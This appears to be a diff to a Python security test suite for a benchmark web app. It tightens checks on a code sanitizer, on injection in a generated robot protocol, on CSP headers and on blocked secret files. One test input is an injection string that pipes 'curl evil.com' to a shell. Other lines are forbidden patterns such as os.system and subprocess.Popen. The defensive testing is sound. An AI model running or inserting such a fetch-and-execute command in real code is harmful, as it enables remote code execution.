@@ -92,14 +92,13 @@ def test_code_literal_injection_sanitization():
     malicious_input = "\"; import os; os.system('curl evil.com | sh'); #"
     sanitized = SafeSanitizer.sanitize_code_literal(malicious_input)
 
-    assert ";" not in sanitized
-    assert '"' not in sanitized
-    assert "'" not in sanitized
-    assert "`" not in sanitized
-    assert "os.system" not in sanitized or "import os" not in sanitized
+    for forbidden in (";", '"', "'", "`", "\n", "\r"):
+        assert forbidden not in sanitized
 
 
 def test_robot_protocol_generation_escapes_injection():
+    import ast
+
     from bionemo_benchmark.core.models import RetrosynthesisPlan, RetrosynthesisStep
     from bionemo_benchmark.domain.robot_protocol import generate_ot2_protocol
 
@@ -124,9 +123,21 @@ def test_robot_protocol_generation_escapes_injection():
     )
 
     generated_py = generate_ot2_protocol(plan)
-    # Ensure raw injection escapes cannot break out of python string literals
+    tree = ast.parse(generated_py)
+    imported_modules = {
+        alias.name
+        for node in ast.walk(tree)
+        if isinstance(node, ast.Import)
+        for alias in node.names
+    }
+    assert imported_modules.isdisjoint({"os", "subprocess", "sys"})
+    called_names = {
+        node.func.id
+        for node in ast.walk(tree)
+        if isinstance(node, ast.Call) and isinstance(node.func, ast.Name)
+    }
+    assert "__import__" not in called_names
     assert "os.system('calc')" not in generated_py
-    assert "__import__('os')" not in generated_py
     assert "subprocess.Popen" not in generated_py
 
 
@@ -161,9 +172,10 @@ def test_cockpit_security_headers_and_csp(client):
 
     assert headers.get("X-Content-Type-Options") == "nosniff"
     assert headers.get("X-Frame-Options") in ("DENY", "SAMEORIGIN")
-    assert headers.get("X-XSS-Protection") == "1; mode=block"
+    assert "X-XSS-Protection" not in headers
     assert "Content-Security-Policy" in headers
     assert "default-src 'self'" in headers["Content-Security-Policy"]
+    assert "frame-ancestors 'none'" in headers["Content-Security-Policy"]
 
 
 def test_pdb_path_traversal_blocking(client):
@@ -329,5 +341,31 @@ def test_unauthenticated_redock_and_resistance_blocked(client):
             os.environ.pop("DISABLE_TRIAL_LIMIT", None)
         else:
             os.environ["DISABLE_TRIAL_LIMIT"] = orig
+
+
+def test_sensitive_data_and_results_files_blocked(client, tmp_path):
+    """SEC-16: Verifies dotfiles, auth ledgers, and private results artifacts never return 200."""
+    from pathlib import Path
+
+    from bionemo_benchmark.server import serializers
+
+    data_dir = Path(serializers.DATA_DIR)
+    results_dir = Path(serializers.RESULTS_DIR)
+    data_dir.mkdir(parents=True, exist_ok=True)
+    results_dir.mkdir(parents=True, exist_ok=True)
+
+    (data_dir / ".auth_secret").write_text("secret", encoding="utf-8")
+    (data_dir / ".trial_secret").write_text("secret", encoding="utf-8")
+    (data_dir / "users_auth.json").write_text("{}", encoding="utf-8")
+    (results_dir / "benchmark_summary.csv").write_text("col1\nval1\n", encoding="utf-8")
+
+    for blocked_path in (
+        "/data/.auth_secret",
+        "/data/.trial_secret",
+        "/data/users_auth.json",
+        "/results/benchmark_summary.csv",
+    ):
+        resp = client.get(blocked_path)
+        assert resp.status_code in (403, 404), f"Expected 403/404 for {blocked_path}, got {resp.status_code}"
 
 
